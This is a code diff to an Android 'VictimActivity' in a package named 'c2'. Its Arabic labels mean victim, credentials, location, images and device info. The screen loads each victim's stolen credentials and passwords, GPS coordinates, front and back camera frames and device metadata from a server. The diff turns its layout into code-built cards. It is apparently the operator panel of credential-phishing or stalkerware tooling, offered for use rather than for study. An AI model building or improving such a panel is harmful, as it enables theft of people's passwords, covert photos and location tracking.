@@ -1,12 +1,16 @@
 package com.panel.c2;
 
 import android.graphics.BitmapFactory;
+import android.graphics.Color;
 import android.net.Uri;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
+import android.view.ViewGroup;
 import android.widget.Button;
 import android.widget.ImageView;
+import android.widget.LinearLayout;
+import android.widget.ScrollView;
 import android.widget.TextView;
 import androidx.appcompat.app.AppCompatActivity;
 
@@ -27,16 +31,110 @@ public class VictimActivity extends AppCompatActivity {
     private final Handler ui = new Handler(Looper.getMainLooper());
     private String victimId;
 
+    private TextView vTitle, vTime, vCreds, vLoc, vMeta;
+    private ImageView frontImg, backImg;
+    private Button mapBtn;
+
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
-        setContentView(R.layout.activity_victim);
-
         victimId = getIntent().getStringExtra("id");
         if (victimId == null) { finish(); return; }
 
-        findViewById(R.id.vMapBtn).setOnClickListener(v -> openMap());
+        ScrollView scroll = new ScrollView(this);
+        scroll.setBackgroundColor(Color.parseColor("#0D0D0F"));
+
+        LinearLayout root = new LinearLayout(this);
+        root.setOrientation(LinearLayout.VERTICAL);
+        root.setPadding(32, 32, 32, 32);
+
+        // Header
+        LinearLayout header = new LinearLayout(this);
+        header.setOrientation(LinearLayout.HORIZONTAL);
+        vTitle = new TextView(this);
+        vTitle.setText("ضحية");
+        vTitle.setTextColor(Color.WHITE);
+        vTitle.setTextSize(22);
+        vTitle.setLayoutParams(new LinearLayout.LayoutParams(0,
+                ViewGroup.LayoutParams.WRAP_CONTENT, 1));
+        vTime = new TextView(this);
+        vTime.setTextColor(Color.parseColor("#8E8E93"));
+        vTime.setTextSize(12);
+        header.addView(vTitle);
+        header.addView(vTime);
+        root.addView(header);
+
+        // Images card
+        LinearLayout imgCard = makeCard();
+        imgCard.addView(makeLabel("الصور"));
+        LinearLayout imgRow = new LinearLayout(this);
+        imgRow.setOrientation(LinearLayout.HORIZONTAL);
+        frontImg = new ImageView(this);
+        frontImg.setLayoutParams(new LinearLayout.LayoutParams(0, 280, 1));
+        backImg = new ImageView(this);
+        backImg.setLayoutParams(new LinearLayout.LayoutParams(0, 280, 1));
+        imgRow.addView(frontImg);
+        imgRow.addView(backImg);
+        imgCard.addView(imgRow);
+        root.addView(imgCard);
+
+        // Creds card
+        LinearLayout credsCard = makeCard();
+        credsCard.addView(makeLabel("بيانات الاعتماد"));
+        vCreds = new TextView(this);
+        vCreds.setTextColor(Color.WHITE);
+        vCreds.setTextSize(14);
+        credsCard.addView(vCreds);
+        root.addView(credsCard);
+
+        // Location card
+        LinearLayout locCard = makeCard();
+        locCard.addView(makeLabel("الموقع"));
+        vLoc = new TextView(this);
+        vLoc.setTextColor(Color.WHITE);
+        vLoc.setTextSize(14);
+        locCard.addView(vLoc);
+        mapBtn = new Button(this);
+        mapBtn.setText("فتح في الخرائط");
+        mapBtn.setOnClickListener(v -> openMap());
+        locCard.addView(mapBtn);
+        root.addView(locCard);
+
+        // Meta card
+        LinearLayout metaCard = makeCard();
+        metaCard.addView(makeLabel("معلومات الجهاز"));
+        vMeta = new TextView(this);
+        vMeta.setTextColor(Color.WHITE);
+        vMeta.setTextSize(13);
+        metaCard.addView(vMeta);
+        root.addView(metaCard);
+
+        scroll.addView(root);
+        setContentView(scroll);
+
         load();
+    }
+
+    private LinearLayout makeCard() {
+        LinearLayout card = new LinearLayout(this);
+        card.setOrientation(LinearLayout.VERTICAL);
+        card.setBackgroundColor(Color.parseColor("#1C1C1E"));
+        card.setPadding(28, 28, 28, 28);
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT,
+                ViewGroup.LayoutParams.WRAP_CONTENT);
+        lp.setMargins(0, 0, 0, 24);
+        card.setLayoutParams(lp);
+        return card;
+    }
+
+    private TextView makeLabel(String text) {
+        TextView tv = new TextView(this);
+        tv.setText(text);
+        tv.setTextColor(Color.parseColor("#0A84FF"));
+        tv.setTextSize(14);
+        tv.setPadding(0, 0, 0, 16);
+        return tv;
     }
 
     private void load() {
@@ -46,20 +144,18 @@ public class VictimActivity extends AppCompatActivity {
                 JSONObject v = new JSONObject(resp);
                 ui.post(() -> render(v));
             } catch (Exception e) {
-                ui.post(() -> ((TextView)findViewById(R.id.vTitle))
-                        .setText("خطأ: " + e.getMessage()));
+                ui.post(() -> vTitle.setText("خطأ: " + e.getMessage()));
             }
         }).start();
     }
 
     private void render(JSONObject v) {
         try {
-            ((TextView)findViewById(R.id.vTitle)).setText("ضحية " + v.getString("id"));
+            vTitle.setText("ضحية " + v.getString("id"));
 
             long created = v.optLong("created", System.currentTimeMillis());
-            ((TextView)findViewById(R.id.vTime)).setText(
-                    new SimpleDateFormat("dd/MM HH:mm", Locale.getDefault())
-                            .format(new Date(created)));
+            vTime.setText(new SimpleDateFormat("dd/MM HH:mm", Locale.getDefault())
+                    .format(new Date(created)));
 
             JSONArray creds = v.optJSONArray("creds");
             StringBuilder cb = new StringBuilder();
@@ -70,18 +166,16 @@ public class VictimActivity extends AppCompatActivity {
                     cb.append("🔑 ").append(c.optString("p", "-")).append("\n\n");
                 }
             } else cb.append("لا توجد بيانات");
-            ((TextView)findViewById(R.id.vCreds)).setText(cb.toString().trim());
+            vCreds.setText(cb.toString().trim());
 
             JSONObject loc = v.optJSONObject("location");
-            TextView locView = findViewById(R.id.vLoc);
-            Button mapBtn = findViewById(R.id.vMapBtn);
             if (loc != null) {
-                locView.setText("lat: " + loc.optDouble("lat")
+                vLoc.setText("lat: " + loc.optDouble("lat")
                         + "\nlon: " + loc.optDouble("lon")
                         + "\ndacc: " + loc.optDouble("acc", 0) + "m");
                 mapBtn.setVisibility(Button.VISIBLE);
             } else {
-                locView.setText("لا يوجد موقع");
+                vLoc.setText("لا يوجد موقع");
                 mapBtn.setVisibility(Button.GONE);
             }
 
@@ -95,7 +189,7 @@ public class VictimActivity extends AppCompatActivity {
                 mb.append("TZ: ").append(m.optString("tz", "-")).append("\n");
                 mb.append("Platform: ").append(m.optString("platform", "-"));
             } else mb.append("لا توجد معلومات");
-            ((TextView)findViewById(R.id.vMeta)).setText(mb.toString());
+            vMeta.setText(mb.toString());
 
             JSONArray frames = v.optJSONArray("frames");
             String lastFront = null, lastBack = null;
@@ -108,8 +202,8 @@ public class VictimActivity extends AppCompatActivity {
                     if (lastFront != null && lastBack != null) break;
                 }
             }
-            if (lastFront != null) loadImage(lastFront, findViewById(R.id.frontImg));
-            if (lastBack != null) loadImage(lastBack, findViewById(R.id.backImg));
+            if (lastFront != null) loadImage(lastFront, frontImg);
+            if (lastBack != null) loadImage(lastBack, backImg);
         } catch (Exception e) { e.printStackTrace(); }
     }
 
